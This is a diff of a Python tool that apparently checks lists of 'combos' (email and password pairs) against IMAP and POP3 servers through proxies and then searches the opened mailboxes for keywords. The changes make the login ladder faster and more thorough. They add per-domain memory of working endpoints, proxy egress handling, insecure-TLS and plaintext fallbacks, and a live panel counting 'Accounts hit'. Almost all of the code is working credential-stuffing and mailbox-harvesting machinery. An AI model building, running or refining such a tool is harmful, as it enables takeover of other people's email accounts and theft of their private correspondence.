+# ---- v13.86 FIX KW-PLAIN-1 / KW-PROVEN-1 / KW-OPEN-2..6: THE TRANSPORT LADDER -
+# Block 087's openers are kept as the BASE and called by name when the rung
+# builder produces nothing, so nothing in 087 has to change and nothing here
+# duplicates their body. The names are captured first, because the wrapper is
+# installed under the original name afterwards and would otherwise resolve to
+# itself.
 _kw_imap_open_base = _kw_imap_open
 _kw_pop_open_base = _kw_pop_open
 
-def _kw_proven_get(email):
+
+def _kw_domain_of(email):
+    """The lower-case domain of a combo's address, or ""."""
+    return str(email or "").split("@")[-1].strip().lower()
+
+
+def _kw_endpoint_get(dom, proto):
+    """The endpoint another account on THIS domain already logged in on, or None.
+
+    v13.86 FIX KW-OPEN-4: the working endpoint was known inside a run and shared
+    with nobody, so eight gci.net accounts produced six scans and two unscanned
+    ones that walked the same dead ladder the first had just walked. This is the
+    memory that ends it: (domain) -> (host, port, mode, proto, ts), per user,
+    process-lifetime, TTL _KW_ENDPOINT_TTL, capped at _KW_ENDPOINT_MAX.
+
+    Per user on purpose - a domain's endpoint is the same answer for everybody,
+    but _user_state() is already the per-user table block 039 heals and it costs
+    one dict fetch. A setdefault key survives the heal, exactly like
+    failed_domain_cache.
+
+    A stale or wrong entry cannot hurt: it is tried FIRST and the ladder falls
+    straight through it on failure.
+    """
+    if not dom:
+        return None
+    try:
+        cache = _user_state().setdefault("kw_endpoint_cache", {})
+    except Exception:
+        return None
+    rec = cache.get(dom)
+    if not isinstance(rec, dict) or not rec.get("host"):
+        return None
+    if str(rec.get("proto") or proto) != proto:
+        return None
+    try:
+        if (time.time() - float(rec.get("ts") or 0.0)) > _KW_ENDPOINT_TTL:
+            cache.pop(dom, None)
+            return None
+        port = int(rec.get("port") or 0)
+    except Exception:
+        return None
+    if not port:
+        return None
+    return {"host": str(rec["host"]), "port": port,
+            "mode": str(rec.get("mode") or "plain")}
+
+
+def _kw_endpoint_put(dom, proto, rung):
+    """Remember the endpoint that just logged in, for every later account here.
+
+    v13.86 FIX KW-OPEN-4: called on EVERY success, from both openers, so the
+    memory is refreshed rather than inherited. Oldest entries are dropped past
+    _KW_ENDPOINT_MAX, so the table cannot grow with the domains seen.
+
+    `rung` is (host, port, mode) as the ladder builds it.
+    """
+    if not dom or not rung:
+        return
+    try:
+        host, port, mode = rung[0], int(rung[1]), rung[2]
+    except Exception:
+        return
+    try:
+        cache = _user_state().setdefault("kw_endpoint_cache", {})
+    except Exception:
+        return
+    try:
+        cache[dom] = {"host": str(host), "port": int(port), "mode": str(mode),
+                      "proto": proto, "ts": time.time()}
+        if len(cache) > _KW_ENDPOINT_MAX:
+            _old = sorted(cache, key=lambda k: float(
+                (cache.get(k) or {}).get("ts") or 0.0))
+            for _k in _old[:len(cache) - _KW_ENDPOINT_MAX]:
+                cache.pop(_k, None)
+    except Exception:
+        pass
+
+
+def _kw_proven_get(email, proven=None):
     """The endpoint this account's verdict was won on, or None.
 
     v13.86 FIX KW-PROVEN-1: written by _kw_note_proven() from the verdict detail
     in block 106. Read defensively - a session that never recorded one, or a
     detail in a shape this cannot parse, simply yields None and the opener falls
     back to the base ladder.
+
+    v13.86 FIX KW-OPEN-3: the per-run job map handed in by the script thread wins
+    over the session copy, so a worker never has to touch session_state to read
+    it and a stale session entry cannot shadow the run's own record.
     """
+    if isinstance(proven, dict):
+        _p = proven.get(str(email or "").strip().lower())
+        if isinstance(_p, dict) and _p.get("host"):
+            try:
+                _port = int(_p.get("port") or 0)
+            except Exception:
+                _port = 0
+            if _port:
+                return {"host": str(_p["host"]), "port": _port,
+                        "proto": str(_p.get("proto") or "imap"),
+                        "mode": str(_p.get("mode") or "plain")}
     try:
         _m = str_lit.session_state.get("kw_proven") or {}
         _p = _m.get(str(email or "").strip().lower())
@@ -25237,6 +25321,7 @@ def _kw_proven_get(email):
         pass
     return None
 
+
 def _kw_note_proven(combo, detail):
     """Record the host:port:transport a verdict was actually won on.
 
@@ -25245,10 +25330,15 @@ def _kw_note_proven(combo, detail):
     endpoint the verification had just used - often after eight dead rungs - was
     paid for a second time by the scan. The detail string carries it as
     "Host: <host> | Port: <port>" plus a STARTTLS marker when that was the rung.
+
     The protocol and the mode are read from the PORT, which is the only part that
     cannot be ambiguous, and an unparseable detail records nothing.
 
     Keyed by the email, oldest dropped past _KW_PROVEN_MAX, reset with the run.
+
+    v13.86 FIX KW-OPEN-4: and the DOMAIN is stamped with it at the same time, so
+    the very first account to scan on a domain also seeds the domain memory -
+    the endpoint is proved by a verdict, not by a lucky dial.
     """
     txt = str(detail or "")
     if not txt:
@@ -25292,225 +25382,384 @@ def _kw_note_proven(combo, detail):
         str_lit.session_state["kw_proven"] = _m
     except Exception:
         pass
+    _kw_endpoint_put(_kw_domain_of(_key), _proto, (_h.group(1), _port, _mode))
+
+
+def _kw_imap_rungs(email, hosts, proven=None):
+    """The ordered, DEDUPED (host, port, mode) ladder for one IMAP open.
+
+    v13.86 FIX KW-OPEN-3: THE ORDER IS THE FIX. Proven endpoint, then this
+    domain's cached endpoint, then the top four hosts on 993 and 143. Nothing is
+    dialled twice: the key is host|port, so a proven host:143 keeps its proven
+    mode and the ladder's own 143 starttls rung for the same host is skipped -
+    which is exactly what "come back to 143" means. The old code walked off to
+    993 and mail.<domain> and never returned to the port that answers.
+
+    Four hosts is deliberate. The old ladder dialled every discovered host on
+    both modes before the plaintext tail, so a six-host domain spent its whole
+    allowance on names nobody had ever answered from.
+    """
+    out, seen = [], set()
+
+    def _add(host, port, mode):
+        host = str(host or "").strip()
+        try:
+            port = int(port)
+        except Exception:
+            return
+        if not host or not port:
+            return
+        k = "%s|%d" % (host.lower(), port)
+        if k in seen:
+            return
+        seen.add(k)
+        out.append((host, port, mode))
+
+    _p = _kw_proven_get(email, proven)
+    if _p and _p.get("proto") == "imap":
+        _add(_p["host"], _p["port"], _p.get("mode") or "ssl")
+    _c = _kw_endpoint_get(_kw_domain_of(email), "imap")
+    if _c:
+        _add(_c["host"], _c["port"], _c.get("mode") or "plain")
+    for _h in [h for h in (hosts or []) if h][:4]:
+        _add(_h, 993, "ssl")
+        _add(_h, 143, "starttls")
+    return out
+
+
+def _kw_pop_rungs(email, hosts, proven=None):
+    """The POP3 twin of _kw_imap_rungs(). 995 SSL, then 110 plain.
+
+    v13.86 FIX KW-OPEN-3: same dedupe and same order. The plaintext 110 rungs are
+    part of the same list here rather than a separate tail, because POP3 has no
+    second mode to fall back to - 110 IS the fallback, so it is budgeted with the
+    rest instead of inheriting what is left.
+    """
+    out, seen = [], set()
+
+    def _add(host, port, mode):
+        host = str(host or "").strip()
+        try:
+            port = int(port)
+        except Exception:
+            return
+        if not host or not port:
+            return
+        k = "%s|%d" % (host.lower(), port)
+        if k in seen:
+            return
+        seen.add(k)
+        out.append((host, port, mode))
+
+    _p = _kw_proven_get(email, proven)
+    if _p and _p.get("proto") == "pop":
+        _add(_p["host"], _p["port"], _p.get("mode") or "ssl")
+    _c = _kw_endpoint_get(_kw_domain_of(email), "pop")
+    if _c:
+        _add(_c["host"], _c["port"], _c.get("mode") or "plain")
+    for _h in [h for h in (hosts or []) if h][:4]:
+        _add(_h, 995, "ssl")
+        _add(_h, 110, "plain")
+    return out
+
+
+def _kw_egress(proxies):
+    """Direct first, then ONE proxy. Never two.
+
+    v13.86 FIX KW-OPEN-2: the old loop ran direct -> proxy -> proxy for EVERY
+    rung, so one rung cost three dials and ~12s of the allowance was a proxy
+    that had already refused the previous rung. The sampled pool is tried for
+    its first entry only; a second proxy on the same host buys almost nothing
+    and costs the whole tail.
+
+    v13.86 FIX KW-OPEN-6: a proxy that answers ProxyPortBlocked is dropped for
+    THAT PORT for the rest of the open (see the callers), because a 403 on a
+    blocked destination port cannot change on the next rung.
+    """
+    eg = [None]
+    for _p in (proxies or []):
+        if _p and _p not in eg:
+            eg.append(_p)
+            break
+    return eg
+
+
+def _kw_imap_try(host, port, mode, px, email, password, ins):
+    """One IMAP dial -> (mail, err_text, err_obj). The mail object is LIVE.
+
+    v13.86 FIX KW-OPEN-5: the mode comes from the rung, not from a hardcoded
+    branch, so a proven "plain 143" rung is dialled PLAIN and not silently
+    upgraded to STARTTLS on a server that just refused it.
+    """
+    mail = None
+    try:
+        if mode == "ssl":
+            mail = ProxyIMAP4SSL(host, int(port), timeout=KW_CONNECT_TIMEOUT,
+                                 proxy_str=px, insecure=ins)
+        elif mode == "starttls":
+            mail = ProxyIMAP4(host, int(port), timeout=KW_CONNECT_TIMEOUT,
+                              proxy_str=px)
+            mail.starttls(ssl_context=_tls_context(host, verify=not ins))
+        else:
+            mail = ProxyIMAP4(host, int(port), timeout=KW_CONNECT_TIMEOUT,
+                              proxy_str=px)
+        _imap_auth(mail, email, password)
+        return mail, "", None
+    except Exception as e:
+        if mail is not None:
+            try:
+                mail.logout()
+            except Exception:
+                pass
+        return None, "%s: %s" % (type(e).__name__, e), e
+
+
+def _kw_pop_try(host, port, mode, px, email, password, ins):
+    """One POP3 dial -> (mail, err_text, err_obj). The mail object is LIVE."""
+    mail = None
+    try:
+        if mode == "ssl" or int(port) == 995:
+            mail = ProxyPOP3SSL(host, int(port) or 995,
+                                timeout=KW_CONNECT_TIMEOUT,
+                                proxy_str=px, insecure=ins)
+        else:
+            mail = ProxyPOP3(host, int(port) or 110,
+                             timeout=KW_CONNECT_TIMEOUT, proxy_str=px)
+        if not pop3_ok(mail.getwelcome()):
+            raise RuntimeError("POP3 invalid welcome banner")
+        if not pop3_ok(mail.user(email.strip())):
+            raise RuntimeError("POP3 user rejected")
+        if not pop3_ok(mail.pass_(password.strip())):
+            raise RuntimeError("POP3 password rejected")
+        return mail, "", None
+    except Exception as e:
+        if mail is not None:
+            try:
+                mail.quit()
+            except Exception:
+                pass
+        return None, "%s: %s" % (type(e).__name__, e), e
+
 
 def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=None):
-    """Verdict endpoint first (direct + proxy + retry), then base ladder, then 143.
+    """Verdict endpoint, domain memory, short ladder, plaintext tail. One round.
 
     v13.86 FIX KW-PROVEN-1: the proven endpoint is tried FIRST on the exact port
     and mode the verdict used.
-
-    v13.86 FIX KW-PLAIN-1: plaintext 143 after the base ladder for providers that
+    v13.86 FIX KW-OPEN-3: and this domain's cached endpoint right behind it, so
+    the second and third account on a domain do not pay the ladder the first one
+    already paid.
+    v13.86 FIX KW-PLAIN-1: plaintext 143 after the ladder, for providers that
     refuse 993 and STARTTLS.
+    v13.86 FIX KW-OPEN-2: ONE round. The old two-round sweep re-dialled the same
+    endpoint six times before moving.
+    v13.86 FIX KW-OPEN-5: a wall of _KW_OPEN_BUDGET with the plaintext tail
+    reserved by _KW_PLAIN_FLOOR, so the tail is always entered with real time.
+    v13.86 FIX KW-OPEN-6: ProxyPortBlocked advances instead of rotating.
 
-    v13.86 FIX KW-PROVEN-3: seventh argument `proven` is required - the job map
-    from the script thread.
-
-    v13.86 FIX KW-OPEN-1: proven is no longer a single DIRECT try. ISP boxes
-    (gci/fuse/zoomtown) that had just authenticated then failed the scan open
-    under concurrent load. Proven now walks every transport in `proxies`
-    (direct first), then one short retry round, before the base ladder.
+    `proven` is the per-run job map from the script thread; the session copy is
+    the fallback. Returns (mail, "") or (None, reason).
     """
-    _prov = None
-    try:
-        if isinstance(proven, dict):
-            _p = proven.get(str(email or "").strip().lower())
-            if isinstance(_p, dict) and _p.get("host"):
-                _port = int(_p.get("port") or 0)
-                if _port:
-                    _prov = {"host": str(_p["host"]), "port": _port,
-                             "proto": str(_p.get("proto") or "imap"),
-                             "mode": str(_p.get("mode") or "plain")}
-    except Exception:
-        _prov = None
-    if _prov is None:
-        _prov = _kw_proven_get(email)
+    rungs = _kw_imap_rungs(email, hosts, proven)
+    if not rungs:
+        return _kw_imap_open_base(email, password, hosts, proxies, trace, ins)
 
-    if _prov and _prov.get("proto") == "imap":
-        _host, _port = _prov["host"], int(_prov["port"])
-        _mode = str(_prov.get("mode") or "ssl")
-        _transports = list(proxies) if proxies else [None]
-        if None not in _transports:
-            _transports = [None] + list(_transports)
-        for _round in (1, 2):
-            for _px in _transports:
-                _mail = None
-                _tag = "direct" if not _px else "proxy"
-                try:
-                    if _mode == "ssl":
-                        _mail = ProxyIMAP4SSL(
-                            _host, _port, timeout=KW_CONNECT_TIMEOUT,
-                            proxy_str=_px, insecure=ins)
-                    elif _mode == "starttls":
-                        _mail = ProxyIMAP4(
-                            _host, _port, timeout=KW_CONNECT_TIMEOUT,
-                            proxy_str=_px)
-                        _mail.starttls(
-                            ssl_context=_tls_context(_host, verify=not ins))
-                    else:
-                        _mail = ProxyIMAP4(
-                            _host, _port, timeout=KW_CONNECT_TIMEOUT,
-                            proxy_str=_px)
-                    _imap_auth(_mail, email, password)
-                    trace("INFO", "imap",
-                          "logged in on %s:%d (proven, %s, round %d)"
-                          % (_host, _port, _tag, _round))
-                    try:
-                        _mail._kw_rung = "%d %s proven" % (_port, _mode)
-                    except Exception:
-                        pass
-                    return _mail, ""
-                except Exception as e:
-                    trace("WARN", "imap", "%s:%d proven %s r%d %s"
-                          % (_host, _port, _tag, _round, type(e).__name__))
-                    if _mail is not None:
-                        try:
-                            _mail.logout()
-                        except Exception:
-                            pass
-            if _round == 1:
-                try:
-                    time.sleep(0.6)
-                except Exception:
-                    pass
+    dom = _kw_domain_of(email)
+    eg = _kw_egress(proxies)
+    blocked = set()
+    t0 = time.time()
+    hard = t0 + _KW_OPEN_BUDGET
+    tail_at = hard - _KW_PLAIN_FLOOR
+    dials = 0
+    best = None          # (rung, was_timeout)
+    head = rungs[:_KW_OPEN_DIALS]
 
-    _mail, _note = _kw_imap_open_base(email, password, hosts, proxies, trace, ins)
-    if _mail is not None:
-        return _mail, _note
-
-    _deadline = time.time() + _KW_PLAIN_BUDGET
-    for _host in [h for h in (hosts or []) if h][:4]:
-        for _p in (proxies or [None]):
-            if time.time() > _deadline:
-                trace("WARN", "imap", "plaintext budget spent - giving up on IMAP")
-                return None, "no IMAP host accepted the login"
-            _tag = "direct" if not _p else "proxy"
-            _mail = None
-            try:
-                _mail = ProxyIMAP4(
-                    _host, 143, timeout=KW_CONNECT_TIMEOUT, proxy_str=_p)
-                _imap_auth(_mail, email, password)
+    for rung in head:
+        if time.time() >= tail_at or dials >= _KW_OPEN_DIALS:
+            break
+        host, port, mode = rung
+        for px in eg:
+            if time.time() >= tail_at:
+                break
+            if px and ("%s|%d" % (px, port)) in blocked:
+                continue
+            dials += 1
+            tag = "direct" if not px else "proxy"
+            mail, err, obj = _kw_imap_try(host, port, mode, px, email, password, ins)
+            if mail is not None:
                 trace("INFO", "imap",
-                      "logged in on %s:143 plaintext (%s)" % (_host, _tag))
+                      "logged in on %s:%d %s (%s)" % (host, port, mode, tag))
                 try:
-                    _mail._kw_rung = "143 plaintext"
+                    mail._kw_rung = "%d %s %s" % (port, mode, tag)
                 except Exception:
                     pass
-                return _mail, ""
-            except Exception as e:
-                trace("WARN", "imap", "%s:143 plain %s %s"
-                      % (_host, _tag, type(e).__name__))
-                if _mail is not None:
-                    try:
-                        _mail.logout()
-                    except Exception:
-                        pass
+                _kw_endpoint_put(dom, "imap", rung)
+                return mail, ""
+            trace("WARN", "imap", "%s:%d %s %s %s"
+                  % (host, port, mode, tag, type(obj).__name__ if obj else err))
+            _to = "timeout" in str(err).lower() or "timed out" in str(err).lower()
+            if best is None or (_to and not best[1]):
+                best = (rung, _to)
+            if isinstance(obj, ProxyPortBlocked):
+                blocked.add("%s|%d" % (px, port))
+                break
+
+    # ---- round 2: the BEST rung only, and only if it timed out ---------------
+    if best is not None and best[1] and (tail_at - time.time()) > 4.0:
+        host, port, mode = best[0]
+        trace("INFO", "imap", "retrying %s:%d %s once (round 2)" % (host, port, mode))
+        for px in eg[:_KW_OPEN_RETRY_DIALS]:
+            if time.time() >= tail_at:
+                break
+            if px and ("%s|%d" % (px, port)) in blocked:
+                continue
+            tag = "direct" if not px else "proxy"
+            mail, err, obj = _kw_imap_try(host, port, mode, px, email, password, ins)
+            if mail is not None:
+                trace("INFO", "imap",
+                      "logged in on %s:%d %s (%s, round 2)" % (host, port, mode, tag))
+                try:
+                    mail._kw_rung = "%d %s %s r2" % (port, mode, tag)
+                except Exception:
+                    pass
+                _kw_endpoint_put(dom, "imap", best[0])
+                return mail, ""
+            trace("WARN", "imap", "%s:%d %s %s r2 %s"
+                  % (host, port, mode, tag, type(obj).__name__ if obj else err))
+            if isinstance(obj, ProxyPortBlocked):
+                blocked.add("%s|%d" % (px, port))
+                break
+
+    # ---- the plaintext tail, on a floor of its own ---------------------------
+    n = 0
+    for host in [h for h in (hosts or []) if h][:4]:
+        for px in eg:
+            if n >= _KW_PLAIN_DIALS or time.time() > hard:
+                break
+            if px and ("%s|%d" % (px, 143)) in blocked:
+                continue
+            n += 1
+            tag = "direct" if not px else "proxy"
+            mail, err, obj = _kw_imap_try(host, 143, "plain", px, email, password, ins)
+            if mail is not None:
+                trace("INFO", "imap", "logged in on %s:143 plaintext (%s)" % (host, tag))
+                try:
+                    mail._kw_rung = "143 plaintext"
+                except Exception:
+                    pass
+                _kw_endpoint_put(dom, "imap", (host, 143, "plain"))
+                return mail, ""
+            trace("WARN", "imap", "%s:143 plain %s %s"
+                  % (host, tag, type(obj).__name__ if obj else err))
+            if isinstance(obj, ProxyPortBlocked):
+                blocked.add("%s|%d" % (px, 143))
+                continue
+    trace("WARN", "imap", "open budget spent - giving up on IMAP")
     return None, "no IMAP host accepted the login"
 
 
 def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None):
-    """Verdict POP endpoint first (direct + proxy + retry), then base, then 110.
+    """POP3 twin of _kw_imap_open_proven. Same wall, same memory, same advance.
 
-    v13.86 FIX KW-OPEN-1: same as IMAP proven - not a single direct try.
+    v13.86 FIX KW-OPEN-5: this is a SEPARATE call with its own wall, which is the
+    other half of the budget fix - the IMAP opener can no longer spend the whole
+    allowance before POP3 is reached.
     """
-    _prov = None
-    try:
-        if isinstance(proven, dict):
-            _p = proven.get(str(email or "").strip().lower())
-            if isinstance(_p, dict) and _p.get("host"):
-                _port = int(_p.get("port") or 0)
-                if _port:
-                    _prov = {"host": str(_p["host"]), "port": _port,
-                             "proto": str(_p.get("proto") or "pop"),
-                             "mode": str(_p.get("mode") or "ssl")}
-    except Exception:
-        _prov = None
-    if _prov is None:
-        _prov = _kw_proven_get(email)
+    rungs = _kw_pop_rungs(email, hosts, proven)
+    if not rungs:
+        return _kw_pop_open_base(email, password, hosts, proxies, trace, ins)
 
-    if _prov and _prov.get("proto") == "pop":
-        _host, _port = _prov["host"], int(_prov["port"])
-        _mode = str(_prov.get("mode") or "ssl")
-        _transports = list(proxies) if proxies else [None]
-        if None not in _transports:
-            _transports = [None] + list(_transports)
-        for _round in (1, 2):
-            for _px in _transports:
-                _mail = None
-                _tag = "direct" if not _px else "proxy"
+    dom = _kw_domain_of(email)
+    eg = _kw_egress(proxies)
+    blocked = set()
+    t0 = time.time()
+    hard = t0 + _KW_OPEN_BUDGET
+    tail_at = hard - _KW_PLAIN_FLOOR
+    dials = 0
+    best = None
+    head = rungs[:_KW_OPEN_DIALS]
+
+    for rung in head:
+        if time.time() >= tail_at or dials >= _KW_OPEN_DIALS:
+            break
+        host, port, mode = rung
+        for px in eg:
+            if time.time() >= tail_at:
+                break
+            if px and ("%s|%d" % (px, port)) in blocked:
+                continue
+            dials += 1
+            tag = "direct" if not px else "proxy"
+            mail, err, obj = _kw_pop_try(host, port, mode, px, email, password, ins)
+            if mail is not None:
+                trace("INFO", "pop", "logged in on %s:%d (%s)" % (host, port, tag))
                 try:
-                    if _mode == "ssl" or int(_port) == 995:
-                        _mail = ProxyPOP3SSL(
-                            _host, _port if _port else 995,
-                            timeout=KW_CONNECT_TIMEOUT,
-                            proxy_str=_px, insecure=ins)
-                    else:
-                        _mail = ProxyPOP3(
-                            _host, _port if _port else 110,
-                            timeout=KW_CONNECT_TIMEOUT, proxy_str=_px)
-                    if not pop3_ok(_mail.getwelcome()):
-                        raise RuntimeError("POP3 invalid welcome banner")
-                    if not pop3_ok(_mail.user(email.strip())):
-                        raise RuntimeError("POP3 user rejected")
-                    if not pop3_ok(_mail.pass_(password.strip())):
-                        raise RuntimeError("POP3 password rejected")
-                    trace("INFO", "pop",
-                          "logged in on %s:%d (proven, %s, round %d)"
-                          % (_host, _port, _tag, _round))
-                    try:
-                        _mail._kw_rung = "%d proven" % _port
-                    except Exception:
-                        pass
-                    return _mail, ""
-                except Exception as e:
-                    trace("WARN", "pop", "%s:%d proven %s r%d %s"
-                          % (_host, _port, _tag, _round, type(e).__name__))
-                    if _mail is not None:
-                        try:
-                            _mail.quit()
-                        except Exception:
-                            pass
-            if _round == 1:
-                try:
-                    time.sleep(0.6)
+                    mail._kw_rung = "%d %s" % (port, tag)
                 except Exception:
                     pass
+                _kw_endpoint_put(dom, "pop", rung)
+                return mail, ""
+            trace("WARN", "pop", "%s:%d %s %s"
+                  % (host, port, tag, type(obj).__name__ if obj else err))
+            _to = "timeout" in str(err).lower() or "timed out" in str(err).lower()
+            if best is None or (_to and not best[1]):
+                best = (rung, _to)
+            if isinstance(obj, ProxyPortBlocked):
+                blocked.add("%s|%d" % (px, port))
+                break
 
-    _mail, _note = _kw_pop_open_base(email, password, hosts, proxies, trace, ins)
-    if _mail is not None:
-        return _mail, _note
-
-    _deadline = time.time() + _KW_PLAIN_BUDGET
-    for _host in [h for h in (hosts or []) if h][:4]:
-        for _p in (proxies or [None]):
-            if time.time() > _deadline:
-                trace("WARN", "pop", "plaintext budget spent - giving up on POP3")
-                return None, "no POP3 host accepted the login"
-            _tag = "direct" if not _p else "proxy"
-            _mail = None
-            try:
-                _mail = ProxyPOP3(
-                    _host, 110, timeout=KW_CONNECT_TIMEOUT, proxy_str=_p)
-                if not pop3_ok(_mail.getwelcome()):
-                    raise RuntimeError("POP3 invalid welcome banner")
-                if not pop3_ok(_mail.user(email.strip())):
-                    raise RuntimeError("POP3 user rejected")
-                if not pop3_ok(_mail.pass_(password.strip())):
-                    raise RuntimeError("POP3 password rejected")
+    if best is not None and best[1] and (tail_at - time.time()) > 4.0:
+        host, port, mode = best[0]
+        trace("INFO", "pop", "retrying %s:%d once (round 2)" % (host, port))
+        for px in eg[:_KW_OPEN_RETRY_DIALS]:
+            if time.time() >= tail_at:
+                break
+            if px and ("%s|%d" % (px, port)) in blocked:
+                continue
+            tag = "direct" if not px else "proxy"
+            mail, err, obj = _kw_pop_try(host, port, mode, px, email, password, ins)
+            if mail is not None:
                 trace("INFO", "pop",
-                      "logged in on %s:110 plaintext (%s)" % (_host, _tag))
+                      "logged in on %s:%d (%s, round 2)" % (host, port, tag))
                 try:
-                    _mail._kw_rung = "110 plaintext"
+                    mail._kw_rung = "%d %s r2" % (port, tag)
                 except Exception:
                     pass
-                return _mail, ""
-            except Exception as e:
-                trace("WARN", "pop", "%s:110 plain %s %s"
-                      % (_host, _tag, type(e).__name__))
-                if _mail is not None:
-                    try:
-                        _mail.quit()
-                    except Exception:
-                        pass
+                _kw_endpoint_put(dom, "pop", best[0])
+                return mail, ""
+            trace("WARN", "pop", "%s:%d %s r2 %s"
+                  % (host, port, tag, type(obj).__name__ if obj else err))
+            if isinstance(obj, ProxyPortBlocked):
+                blocked.add("%s|%d" % (px, port))
+                break
+
+    # ---- the 110 tail, on a floor of its own --------------------------------
+    n = 0
+    for host in [h for h in (hosts or []) if h][:4]:
+        for px in eg:
+            if n >= _KW_PLAIN_DIALS or time.time() > hard:
+                break
+            if px and ("%s|%d" % (px, 110)) in blocked:
+                continue
+            n += 1
+            tag = "direct" if not px else "proxy"
+            mail, err, obj = _kw_pop_try(host, 110, "plain", px, email, password, ins)
+            if mail is not None:
+                trace("INFO", "pop", "logged in on %s:110 plaintext (%s)" % (host, tag))
+                try:
+                    mail._kw_rung = "110 plaintext"
+                except Exception:
+                    pass
+                _kw_endpoint_put(dom, "pop", (host, 110, "plain"))
+                return mail, ""
+            trace("WARN", "pop", "%s:110 plain %s %s"
+                  % (host, tag, type(obj).__name__ if obj else err))
+            # KW-OPEN-6: a blocked port cannot change on the next host either -
+            # the proxy is dropped for 110 for the rest of this open.
+            if isinstance(obj, ProxyPortBlocked):
+                blocked.add("%s|%d" % (px, 110))
+                continue
+    trace("WARN", "pop", "open budget spent - giving up on POP3")
     return None, "no POP3 host accepted the login"
 
 
@@ -25519,6 +25768,7 @@ def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None
 # are what every scan from here on resolves.
 _kw_imap_open = _kw_imap_open_proven
 _kw_pop_open = _kw_pop_open_proven
+
 
 def _kw_rescan_unscanned():
     """Re-queue every unscanned account for the SCAN only. Script thread.
@@ -25553,6 +25803,10 @@ def _kw_rescan_unscanned():
     v13.86 FIX KW-PLAIN-1: and the retry is no longer the same wall - the opener
     now tries the endpoint the verdict used and a plaintext rung, which is what
     makes a second attempt able to produce a different answer at all.
+
+    v13.86 FIX KW-OPEN-4: AND THE DOMAIN MEMORY IS WHY A SECOND ACCOUNT ON THE
+    SAME DOMAIN IS NOT A RETRY AT ALL - the endpoint a sibling already logged in
+    on is tried before the ladder, so these accounts usually open first try.
     """
     try:
         pending = list(str_lit.session_state.get("kw_unscanned") or [])
@@ -25586,13 +25840,15 @@ def _kw_rescan_unscanned():
             "success",
             f"Re-queued **{sent}** of {len(pending)} unscanned account(s) for the "
             f"scan only - no re-check, no new verdict. They open the endpoint the "
-            f"verdict already won on first and 143/110 plaintext after it, and the "
-            f"list below empties as each one is read. A retry that fails again comes "
-            f"straight back onto it.")
+            f"verdict already won on first, then the endpoint another account on "
+            f"the same domain already opened, then 143/110 plaintext, and the "
+            f"list below empties as each one is read. A retry that fails again "
+            f"comes straight back onto it.")
     else:
         str_lit.session_state["_kw_rescan_flash"] = (
             "warning", "Nothing could be queued - the scan pool refused them. Try "
-                       "again in a moment.")
+            "again in a moment.")
+
 
 def _kw_filter_options(rows):
     """The accounts and keywords the selectors may offer. Never raises.
@@ -25602,10 +25858,8 @@ def _kw_filter_options(rows):
     before the engine had read a mailbox - 129 of them could only ever produce an
     empty panel. The selectors are for reading hits, so they offer exactly what
     can be read:
-
       accounts  every account that produced a hit row
       keywords  every keyword the count table and the rows carry
-
     De-duplicated, sorted, bounded. A run that produced no hits offers nothing,
     and the block is not drawn at all in that case.
     """
@@ -25622,6 +25876,7 @@ def _kw_filter_options(rows):
         _k.extend(str(_x) for _x in (_r.get("counts") or {}))
     return (sorted(dict.fromkeys(_x for _x in _a if _x))[:KW_FILTER_ACCT_CAP],
             sorted(dict.fromkeys(_x for _x in _k if _x))[:KW_FILTER_KW_CAP])
+
 
 def _kw_acct_labels(rows):
     """Per-account label: "address - country - words that hit - occurrences".
@@ -25665,6 +25920,7 @@ def _kw_acct_labels(rows):
                      + " - " + str(_slot["n"]))
     return _out
 
+
 def _kw_filter_prune(key, options):
     """Drop selections that no longer exist, BEFORE the widget is constructed.
 
@@ -25691,17 +25947,25 @@ def _kw_filter_prune(key, options):
         except Exception:
             pass
 
+
 def render_kw_panel():
     """The live hit panel. Cheap, module level, repainted by block 106.
 
     v13.86 FIX KW-FILTER-3: the filter widgets live in _kw_filter_slot and are
     constructed ONCE per script run, ABOVE the empty guard - see the long note at
     the head of this block for why each of the three old faults existed.
+
     v13.86 FIX KW-FILTER-4: and they are only constructed once there is a row to
     filter, so nothing is offered that cannot be read.
+
     v13.86 FIX KW-EMPTY-1: and an empty-mailbox figure counts as content - both
     guards carry it, so a run whose only outcome was empty mailboxes paints the
     card row instead of the "no keyword scan yet" caption.
+
+    v13.86 FIX KW-EMPTY-3: and the FOURTH CARD IS THE MERGED ONE. The clean and
+    empty cards said the same thing twice; they are one card now, labelled
+    "Account scanned no hit found in the mailbox", carrying kw_cleared_n - which
+    already counts both, so nothing is added or subtracted to draw it.
     """
     if not str_lit.session_state.get("bb_kw_panel_show"):
         return
@@ -25741,7 +26005,6 @@ def render_kw_panel():
         except Exception:
             pass
     _kw_live_state_save()
-
     try:
         pend_n = int(kw_pending() or 0)
     except Exception:
@@ -25863,7 +26126,6 @@ def render_kw_panel():
         _sel_k = list(_kw_opts)
     _sel_a_set = set(_sel_a)
     _sel_k_set = set(_sel_k)
-
     _frows = []
     for _r in rows:
         if _acct_opts and str(_r.get("email") or "").strip() not in _sel_a_set:
@@ -25871,25 +26133,25 @@ def render_kw_panel():
         _rc = dict(_r.get("counts") or {})
         if _kw_opts:
             _rc = {k: v for k, v in _rc.items() if str(k) in _sel_k_set}
-            if not _rc:
-                continue
+        if not _rc:
+            continue
         _nr = dict(_r)
         _nr["counts"] = _rc
         _nr["total"] = sum(int(v or 0) for v in _rc.values())
         _frows.append(_nr)
-
     _fcounts = {}
     for _r in _frows:
         for _k, _v in (_r.get("counts") or {}).items():
             _fcounts[_k] = int(_fcounts.get(_k, 0)) + int(_v or 0)
     if not _fcounts and counts and not _kw_opts:
         _fcounts = dict(counts)
-
     _occ = (sum(int(v or 0) for v in _fcounts.values())
             or sum(int(r.get("total") or 0) for r in _frows))
+
     # KW-ACCT-2: distinct mailboxes behind the rows, not messages and not hits.
     _acct_hit_n = len({str(_r.get("email") or "").strip()
                        for _r in _frows if str(_r.get("email") or "").strip()})
+
     # v13.86 FIX KW-EMPTY-2: the clean, empty and skipped figures, and the number
     # of mailboxes actually read. The read figure is what proves the scan is
     # alive on a run that has found nothing yet.
@@ -25939,20 +26201,15 @@ def render_kw_panel():
             + str(_acct_hit_n) + "</div>"
             "<div style='font-size:12px;opacity:.75;margin-top:4px'>Accounts hit</div>"
             "</div>"
-            # v13.86 FIX KW-EMPTY-2: the two figures that move on a run that has
-            # found nothing. Clean beside empty, so "it is reading mailboxes and
-            # the words are not there" is visible instead of a screen of zeros.
